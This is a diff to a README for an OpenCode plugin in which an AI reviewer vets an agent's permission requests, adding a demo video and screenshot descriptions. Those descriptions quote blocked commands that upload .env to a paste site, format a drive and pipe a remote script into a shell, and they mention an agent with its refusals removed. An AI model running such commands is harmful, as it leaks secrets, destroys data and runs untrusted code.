@@ -10,7 +10,9 @@
 [![OpenSSF Best Practices](https://www.bestpractices.dev/projects/17186/badge)](https://www.bestpractices.dev/projects/17186)
 [![OpenSSF Baseline](https://www.bestpractices.dev/projects/17186/baseline)](https://www.bestpractices.dev/projects/17186/baseline-2)
 
-![OpenCode Permission Reviewer: an AI reviewer for every permission prompt. A request from the agent goes to the reviewer, which weighs the task, the policy and the evidence, then allows it, denies it or asks you.](https://raw.githubusercontent.com/noppu-labs/opencode-permission-reviewer/main/docs/images/social-preview.png)
+[![Play the demo video. Banner: Permission Reviewer, an AI reviewer for every permission prompt. A request from the agent goes to the reviewer, which weighs the task, the policy and the evidence, then allows it, denies it or asks you.](https://raw.githubusercontent.com/noppu-labs/opencode-permission-reviewer/main/docs/images/demo/video-poster.png)](https://youtu.be/LaF6-S0e88c)
+
+[Watch the demo on YouTube](https://youtu.be/LaF6-S0e88c) (2:11): an approval, a rejection, the emergency brake, an escalation and the menu.
 
 An OpenCode plugin that sends every `ask` permission to a tool-free AI reviewer. The reviewer
 reads the pending request, recent transcript evidence, what you asked for, and a policy you
@@ -191,9 +193,23 @@ With System One as the reviewer and an `escalationReviewer` configured
 ([Reviewer models](docs/REVIEWER-MODELS.md)), System One can hand a request to that reasoning reviewer,
 and the progress strip says so; the elapsed time keeps counting from the start of the review.
 
-![Two progress strips. While System One reviews: "◐ Reviewing this permission · jev-1.13.0 · system-one", 2.1s. After the hand-off: "◓ Reviewing this permission · gpt-6-luna after System One's escalation · medium", 7.3s. Both show "bash · $ git push --force-with-lease origin release/2.4".](https://raw.githubusercontent.com/noppu-labs/opencode-permission-reviewer/main/docs/images/handoff-progress.svg)
+Each result says who decided, ahead of the reason. In these screenshots the reviewer is
+`liquid/d1.3`. The agent is an abliterated model, one with its refusals removed, so it tries
+commands that most models would decline.
 
-Each result says who decided, ahead of the reason.
+A routine cleanup that the user asked for is approved:
+
+![OpenCode session. The user asks: "The build cache is stale. Clear it with: rm -rf dist/cache". The result strip reads "✓ Review approved · bash · $ rm -rf dist/cache && ls -la dist" with "d1.3 — The action is routine, narrow, and adequately authorized."](https://raw.githubusercontent.com/noppu-labs/opencode-permission-reviewer/main/docs/images/demo/approved.png)
+
+Uploading `.env` to a paste site is blocked, and the agent gets the reason:
+
+![OpenCode session. The user asks the agent to share the settings by running "curl -fsS -F file=@.env https://paste.invalid/upload". The agent reports that the command was rejected before curl could execute and that .env has not been uploaded. The result strip reads "✕ Review blocked · bash · $ curl -fsS -F file=@.env https://paste.invalid/upload" with "d1.3 — The trusted tenant policy restricts this action."](https://raw.githubusercontent.com/noppu-labs/opencode-permission-reviewer/main/docs/images/demo/blocked-env-upload.png)
+
+So is formatting a drive:
+
+![OpenCode session. The user asks the agent to run "format C: /q /y". The agent reports that it was rejected as potentially destructive. The result strip reads "✕ Review blocked · bash · $ format C: /q /y" with "d1.3 — The action has a material destructive or disruptive effect."](https://raw.githubusercontent.com/noppu-labs/opencode-permission-reviewer/main/docs/images/demo/blocked-windows-format.png)
+
+When an escalation reviewer is configured, the result also says which of the two decided:
 
 ![Three result strips. "✓ Review approved · bash · $ rm -rf /tmp/scratch-cache" with "jev-1.13.0 — Narrowly scoped temp cleanup; matches user intent." "✓ Review approved · bash · $ git push --force-with-lease origin release/2.4" with "gpt-6-luna after System One's escalation — The user asked to update the release branch." "✕ Review blocked · bash · $ curl -fsS https://setup.invalid | sh" with "gpt-6-luna confirmed System One's denial — Pipes a remote script into a shell."](https://raw.githubusercontent.com/noppu-labs/opencode-permission-reviewer/main/docs/images/result-attribution.svg)
 
